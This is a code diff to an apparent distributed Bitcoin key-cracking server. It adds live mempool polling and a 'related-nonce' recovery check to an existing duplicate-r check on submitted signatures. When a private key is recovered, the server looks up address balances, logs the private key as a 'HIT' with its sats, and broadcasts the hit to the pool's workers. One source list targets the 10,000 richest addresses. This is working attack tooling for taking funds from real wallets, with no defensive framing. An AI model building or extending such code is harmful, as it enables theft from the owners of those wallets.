@@ -122,6 +122,7 @@ class NonceSources:
             os.path.abspath(path)) or "."
         self._lists = {}            # name -> [addresses] (None = blocks)
         self._units = {}            # name -> optional unit override
+        self._mempool = set()       # names that poll mempool.space
         self.registry = SourceRegistry.__new__(SourceRegistry)
         self.registry.sources = {}
         specs = {}
@@ -138,6 +139,15 @@ class NonceSources:
                 "nonce-rich10000": {"file": "rich10000_addrs.txt"},
             }
         for name, spec in specs.items():
+            if spec.get("type") == "mempool":
+                # live mempool watcher: each unit = one poll cycle of
+                # recent unconfirmed txs. Sentinel range never exhausts.
+                self._lists[name] = None
+                self._mempool.add(name)
+                self._units[name] = int(spec.get("unit", 1))
+                self.registry.add_source(
+                    name, "mempool", [["0", str(1 << 40)]])
+                continue
             if spec.get("type") == "blocks":
                 # block-height range source. Default = last ~30k blocks
                 # (~200 days) ending at the current tip. "archival"
@@ -215,6 +225,16 @@ class NonceSources:
         return self.registry.next_assignment(name, scanned, unit, cursor)
 
 
+def _recover_related_bounded(sigs):
+    """recover_related wrapper: returns (d, c) or None, never raises.
+    Caps pair count so a hot pubkey can't stall the event loop."""
+    try:
+        from .noncecheck import recover_related
+        return recover_related(sigs[:33], max_c=256, anchor_first=True)
+    except Exception:
+        return None
+
+
 class NoncePoolServer:
     def __init__(self, ledger, sources: NonceSources, unit_addrs: int = 25,
                  balance_fn=None, on_hit=None, pool_name: str = "nonce",
@@ -232,6 +252,7 @@ class NoncePoolServer:
                          for n in sources.names()}
         self._server = None
         self._checked_pairs = set()   # (pubkey,r) already recovery-tested
+        self._checked_rel = set()     # (pubkey,r,s) related-nonce tested
 
     async def start(self, host="0.0.0.0", port=17412):
         # sig batches can be MBs of JSON per line -- raise the stream limit
@@ -339,9 +360,12 @@ class NoncePoolServer:
         w.last_source = source
         spec = self.sources.registry.sources[source]
         is_blocks = self.sources._lists.get(source) is None
+        is_mempool = source in getattr(self.sources, "_mempool", set())
         msg = {"op": "assignment", "source": source,
                "start": start, "end": end}
-        if is_blocks:
+        if is_mempool:
+            msg["mode"] = "mempool"
+        elif is_blocks:
             msg["mode"] = "blocks"
             msg["heights"] = list(range(start, end))
         else:
@@ -417,18 +441,65 @@ class NoncePoolServer:
             clean.append(rec)
         inserted = await asyncio.get_event_loop().run_in_executor(
             None, self.ledger.add_nonce_sigs, clean)
+        loop = asyncio.get_event_loop()
         # dup-r check on the pairs this batch touched
         pairs = {(r["pubkey"], r["r"]) for r in clean}
         groups = 0
         for pub, r in pairs:
-            rows = await asyncio.get_event_loop().run_in_executor(
+            rows = await loop.run_in_executor(
                 None, self.ledger.nonce_group, pub, r)
             if len(rows) >= 2 and (pub, r) not in self._checked_pairs:
                 self._checked_pairs.add((pub, r))
                 groups += 1
                 await self._try_recover(pub, r, rows)
+        # related-nonce check: new sigs vs everything stored under the
+        # same pubkey (k_b = k_a +/- c). Bounded: each (pubkey,r,s)
+        # tested once, stored sigs capped at 500.
+        rel = 0
+        by_pub = {}
+        for rec in clean:
+            key = (rec["pubkey"], rec["r"], rec["s"])
+            if key in self._checked_rel:
+                continue
+            self._checked_rel.add(key)
+            by_pub.setdefault(rec["pubkey"], []).append(rec)
+        for pub, recs in by_pub.items():
+            rows = await loop.run_in_executor(
+                None, self.ledger.nonce_pubkey_sigs, pub)
+            if len(rows) < 2:
+                continue
+            stored = []
+            for prow, r_, s_, z_, txid, vin, addr, worker in rows:
+                try:
+                    stored.append({"pubkey": prow, "r": int(r_, 16),
+                                   "s": int(s_, 16),
+                                   "z": int(z_, 16) if z_ else None})
+                except ValueError:
+                    continue
+            new_sigs = []
+            for rec in recs:
+                try:
+                    new_sigs.append({"pubkey": rec["pubkey"],
+                                     "r": int(rec["r"], 16),
+                                     "s": int(rec["s"], 16),
+                                     "z": int(rec["z"], 16)
+                                     if rec.get("z") else None})
+                except ValueError:
+                    continue
+            for ns in new_sigs:
+                cands = [s for s in stored
+                         if s["r"] != ns["r"] or s["s"] != ns["s"]]
+                if not cands:
+                    continue
+                res = await loop.run_in_executor(
+                    None, _recover_related_bounded, [ns] + cands[:64])
+                if res is not None:
+                    d, c = res
+                    rel += 1
+                    await self._credit_recovery(
+                        d, pub, ns["r"], f"related-nonce c={c}")
         await w.send({"op": "sigs_ok", "inserted": inserted,
-                      "dup_groups": groups})
+                      "dup_groups": groups, "rel_groups": rel})
 
     async def _try_recover(self, pubkey: str, r_hex: str, rows):
         """rows: [(pubkey,r,s,z,txid,vin,addr,worker), ...] same r."""
@@ -453,6 +524,13 @@ class NoncePoolServer:
                               f"pub={pubkey[:16]} r={r_hex[:16]}"
                               f"{' schnorr' if schnorr else ''}")
             return
+        await self._credit_recovery(d, pubkey, r_hex, "dup-r")
+
+    async def _credit_recovery(self, d: int, pubkey: str,
+                               r_hex: str, kind: str):
+        """Shared tail: dedupe -> derive addrs -> balance check ->
+        record_hit -> broadcast. Server-side, unforgeable."""
+        schnorr = len(pubkey) == 64
         priv_hex = f"{d:064x}"
         if self.ledger.privkey_recorded(priv_hex):
             return
@@ -478,13 +556,13 @@ class NoncePoolServer:
             if bal > best_bal:
                 best_addr, best_bal = a, bal
         self.ledger.event(
-            self.pool_name, "server", "dup_r_recovered",
-            f"pub={pubkey[:20]} bal={best_bal} addr={best_addr}")
+            self.pool_name, "server", "nonce_recovered",
+            f"{kind} pub={pubkey[:20]} bal={best_bal} addr={best_addr}")
         if not best_addr or best_bal <= 0:
             return
         hid = self.ledger.record_hit(
             self.pool_name, f"nonce:{pubkey[:16]}...", priv_hex,
-            best_addr, best_bal, source="nonce-reuse")
+            best_addr, best_bal, source=kind)
         self.on_hit(priv_hex, best_addr, best_bal, hid)
         for c in list(self._conns):
             if c.name:
@@ -495,4 +573,4 @@ class NoncePoolServer:
                 except Exception:
                     pass
         print(f"[noncepool] HIT {best_addr} {best_bal} sats "
-              f"(k-reuse, found_key #{hid})")
+              f"({kind}, found_key #{hid})")
